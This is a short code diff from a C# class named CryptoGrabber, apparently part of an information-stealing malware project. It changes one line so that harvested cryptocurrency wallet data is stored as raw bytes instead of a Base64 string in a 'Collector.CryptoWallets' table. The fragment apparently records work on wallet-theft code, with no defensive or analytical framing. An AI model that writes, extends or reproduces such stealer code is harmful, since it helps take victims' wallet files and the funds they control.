@@ -48,7 +48,7 @@ public static class CryptoGrabber
 
         if (ms.Length > 0)
         {
-            Collector.CryptoWallets[walletName] = Convert.ToBase64String(ms.ToArray());
+            Collector.CryptoWallets[walletName] = ms.ToArray();
         }
     }
 }
